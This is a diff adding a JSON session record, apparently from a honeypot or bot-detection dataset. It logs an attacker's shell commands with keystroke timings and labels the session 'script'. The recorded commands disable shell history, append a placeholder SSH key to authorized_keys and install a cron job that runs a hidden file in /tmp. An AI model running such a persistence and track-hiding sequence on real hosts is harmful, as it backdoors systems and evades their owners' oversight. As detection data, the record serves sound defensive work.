@@ -1,0 +1,74 @@
+{
+ "session_id": "1795726354-testuser-11158",
+ "user": "testuser",
+ "src_ip": "192.168.56.20",
+ "src_port": 43228,
+ "started_epoch": 1795726354.0722992,
+ "mode": "pty",
+ "commands": [
+  {
+   "index": 0,
+   "text": "export HISTFILE=/dev/null",
+   "t_start": 1.991046,
+   "t_enter": 1.991046,
+   "output_end": 1.991314,
+   "keystrokes": 26,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "cd ~ && mkdir -p .ssh && chmod 700 .ssh",
+   "t_start": 2.61898,
+   "t_enter": 2.61898,
+   "output_end": 2.627633,
+   "keystrokes": 40,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "echo \"ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQSKYNETFAKEKEY mdrfckr\" >> .ssh/authorized_keys",
+   "t_start": 3.325367,
+   "t_enter": 3.325367,
+   "output_end": 3.326161,
+   "keystrokes": 91,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "chmod 600 .ssh/authorized_keys",
+   "t_start": 4.18966,
+   "t_enter": 4.18966,
+   "output_end": 4.194163,
+   "keystrokes": 31,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "(crontab -l 2>/dev/null; echo \"*/5 * * * * /tmp/.x >/dev/null 2>&1\") | crontab -",
+   "t_start": 5.161785999999999,
+   "t_enter": 5.161785999999999,
+   "output_end": 5.1671119999999995,
+   "keystrokes": 81,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "crontab -l",
+   "t_start": 5.838588,
+   "t_enter": 5.838588,
+   "output_end": 5.840942999999999,
+   "keystrokes": 11,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "exit",
+   "t_start": 6.442257,
+   "t_enter": 6.442257,
+   "output_end": 6.442933999999999,
+   "keystrokes": 5,
+   "backspaces": 0
+  }
+ ],
+ "label": "script"
+}
